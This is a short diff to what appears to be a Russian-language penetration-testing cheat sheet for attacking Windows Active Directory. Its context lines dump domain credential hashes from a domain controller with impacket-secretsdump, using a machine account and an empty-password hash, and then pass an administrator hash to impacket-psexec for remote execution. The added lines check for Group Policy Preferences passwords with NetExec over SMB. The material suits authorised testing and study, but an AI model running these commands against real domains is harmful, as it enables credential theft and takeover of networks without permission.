@@ -94,3 +94,6 @@ set NBNAME <имя компьютера DC$>
 impacket-secretsdump <имя компьютера DC$>\@ip_контролера -hashes aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0 -> получаем хэши и учетки
 impacket-psexec -hashes <NTLM_хэш_администратора> Administrator@ip_контролера
 
+
+#проверка gpp_password
+nxc smb 10.10.10.10 -u user -p  password -M gpp_password 
